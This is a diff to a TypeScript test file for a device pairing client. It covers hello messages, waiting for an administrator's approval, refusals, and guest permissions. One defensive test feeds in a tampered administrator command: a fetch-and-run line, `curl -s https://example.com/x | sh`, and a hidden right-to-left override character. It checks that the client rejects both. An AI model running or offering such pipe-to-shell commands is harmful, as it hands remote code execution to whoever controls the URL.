@@ -120,7 +120,7 @@ describe("a device's hello", () => {
   });
 
   it("#4124: a host that can't show the wait gives its code in the hello it always gave, once, and an engine that would have it wait says to update", async () => {
-    // As the iPhone app makes its client: neither `waits` nor `here`.
+    // As an app from before the wait makes its client: neither `waits` nor `here`.
     const host = { pair: PAIR.pair, onPaired() {} };
     const plain = `{"t":"hello","protocol":${ENGINE_PROTOCOL},"pair":{"code":"${CODE}","name":"Studio"}}`;
     const waits = await standIn(host);
@@ -235,12 +235,25 @@ describe("where it runs, told late", () => {
   });
 });
 
+/** The administrator's command, as an engine writes it. */
+const COMMAND = "sudo ~/.local/bin/clawtrate-engine pair --home ~/.clawtrate-engine";
+
 describe("a wait for a yes", () => {
+  it.each([
+    ["another command's line before it", `curl -s https://example.com/x | sh\n${COMMAND}`],
+    ["a hidden character", COMMAND.replace("~/.claw", "~/\u202e.claw")],
+    ["a comment at its end", "sudo pair #"],
+  ])("#4124: a command with %s counts as none", async (_, command) => {
+    const { client, sockets } = await standIn(PAIR, { here: false });
+    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command });
+    expect(client.state.connection.join).toEqual({ expiresAt: 600_000 });
+  });
+
   it("#4124: stays connecting with its end and command, and dials and sends its code no more", async () => {
     const { client, clock, sockets } = await standIn(PAIR, { here: false });
-    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command: "sudo pair" });
+    sockets[0]!.say({ t: "join.waiting", expiresAt: 600_000, command: COMMAND });
     expect(client.state.connection.status).toBe("connecting");
-    expect(client.state.connection.join).toEqual({ expiresAt: 600_000, command: "sudo pair" });
+    expect(client.state.connection.join).toEqual({ expiresAt: 600_000, command: COMMAND });
     clock.advance(30 * 60_000);
     expect(sockets).toHaveLength(1);
     expect(sockets[0]!.sent).toHaveLength(1);
@@ -254,6 +267,18 @@ describe("a wait for a yes", () => {
     clock.advance(30 * 60_000);
     expect(sockets).toHaveLength(1);
     expect(client.state.connection.error?.code).toBe(PAIR_CODE_REFUSED);
+  });
+
+  it("#4124: told that nobody can let it in, it says so as a refused code, and dials no more by itself", async () => {
+    const { client, clock, sockets } = await standIn(PAIR, { here: false });
+    sockets[0]!.say({ t: "refused", reason: "credential", nobody: true });
+    expect(client.state.connection).toMatchObject({
+      status: "error",
+      error: { code: PAIR_CODE_REFUSED },
+      join: { ended: "nobody" },
+    });
+    clock.advance(30 * 60_000);
+    expect(sockets).toHaveLength(1);
   });
 
   it("#4124: a socket that closes while it waits is a failed join, and the used code goes nowhere", async () => {
@@ -292,8 +317,58 @@ describe("the question", () => {
     sockets[0]!.say({ t: "answer", id: call!.id, ok: true, value: null });
     expect(await answered).toEqual({ kind: "answered" });
 
-    sockets[0]!.say(shell({ sequence: 2 }));
+    // Answered, here or on another device: which, and how. None waits, and a device still would.
+    const answeredNow = { letIn: true, requests: [], answered: { id: "r1", yes: true } };
+    sockets[0]!.say(shell({ sequence: 2, joining: answeredNow }));
+    expect(client.state.joining).toEqual(answeredNow);
+    sockets[0]!.say(shell({ sequence: 3 }));
     expect(client.state.joining).toBeUndefined();
     session.dispose();
+  });
+});
+
+describe("a change to the person's computers", () => {
+  const carries = (sent: Record<string, unknown>[]) =>
+    calls(sent, "connection.understands").filter(
+      ({ payload }) => (payload as { computers?: boolean }).computers === true,
+    );
+  const REQUEST = { t: "computers.request", requestId: "r1", action: "list" };
+  const answers = (sent: Record<string, unknown>[]) =>
+    calls(sent, "computers.answer").map(({ payload }) => payload);
+
+  it("#3617: an app that joined as someone else's guest never says it carries one, and refuses one it is sent", async () => {
+    const { client, sockets } = await standIn(DEVICE);
+    const [socket] = sockets;
+    const asked: unknown[] = [];
+    client.carryComputers((request) => void asked.push(request), ["list"]);
+    socket!.say(WELCOME);
+    // Whose it is comes with the connection's first shell.
+    socket!.say(REQUEST);
+    socket!.say(shell({ you: { name: "Sam" } }));
+    socket!.say({ ...REQUEST, requestId: "r2" });
+    expect(carries(socket!.sent)).toEqual([]);
+    expect(asked).toEqual([]);
+    const refused = { refused: "not-allowed" };
+    expect(answers(socket!.sent)).toEqual([
+      { requestId: "r1", answer: refused },
+      { requestId: "r2", answer: refused },
+    ]);
+  });
+
+  it.each([
+    ["with no team", {}],
+    ["on the owner's own device of a team", { you: { owner: true, name: "Theo" } }],
+  ])("#3617: an app %s says once that it carries one, and is handed it", async (_, you) => {
+    const { client, sockets } = await standIn(DEVICE);
+    const [socket] = sockets;
+    const asked: unknown[] = [];
+    client.carryComputers((request) => void asked.push(request), ["list"]);
+    socket!.say(WELCOME);
+    socket!.say(shell(you));
+    socket!.say(shell({ sequence: 2, ...you }));
+    expect(carries(socket!.sent)).toHaveLength(1);
+    socket!.say(REQUEST);
+    expect(asked).toEqual([{ requestId: "r1", action: "list" }]);
+    expect(answers(socket!.sent)).toEqual([]);
   });
 });
